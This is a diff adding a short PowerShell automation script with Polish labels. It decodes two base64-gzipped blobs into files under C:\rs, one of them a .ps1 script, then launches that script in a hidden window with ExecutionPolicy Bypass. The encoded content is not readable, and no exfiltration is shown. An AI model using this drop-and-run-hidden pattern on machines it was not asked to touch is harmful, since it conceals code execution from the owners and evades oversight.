@@ -1,0 +1,13 @@
+bez-zrzutu
+limit 90
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\zm.txt') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICH4lOGsCA3ptLnR4dACV0EsKgzAYBOC9p5gDZBH946vbolAK9gxaQwnUJGhEzenb0kUfbhRmO8PH+E7VemHQdV97hAfYxdUaKSUpQyM9TGvNpGTrFWLB4OHkzcC+os2kl+7dUCNa0/RegjhDRCmhG56ruKvBSaBUd1kZV5pRt8V8ldYpo5FxnnLOI8yxCPwPRXxRaEURtIWSMyThToigP0j2gcTrTyjfAolChnjvJZQH50t1Ko7BA9tpLRelAQAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\zm.txt'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\zm.txt').Length
+XX
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\bieg-siec5.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICIYlOGsCA3RtcC53NVFxN05ZMnhzAHu/e39yioKzVUxRMZeSra2tgqlCbrESF1ggJjkjP6XKSLcgMzVZL7UiVSHcKiY3MSc1BqjIQsfYSCdRIS+1pDy/KJtLydvfz9PVWYkLAMZSLodQAAAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\bieg-siec5.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\bieg-siec5.ps1').Length
+XX
+psu! <<XX
+Remove-Item C:\rs\out-siec5.txt -ErrorAction Ignore; Start-Process cmd -WindowStyle Hidden -ArgumentList '/c powershell -NoProfile -ExecutionPolicy Bypass -File C:\rs\bieg-siec5.ps1 > C:\rs\out-siec5.txt 2>&1'; 'ruszylo'
+XX
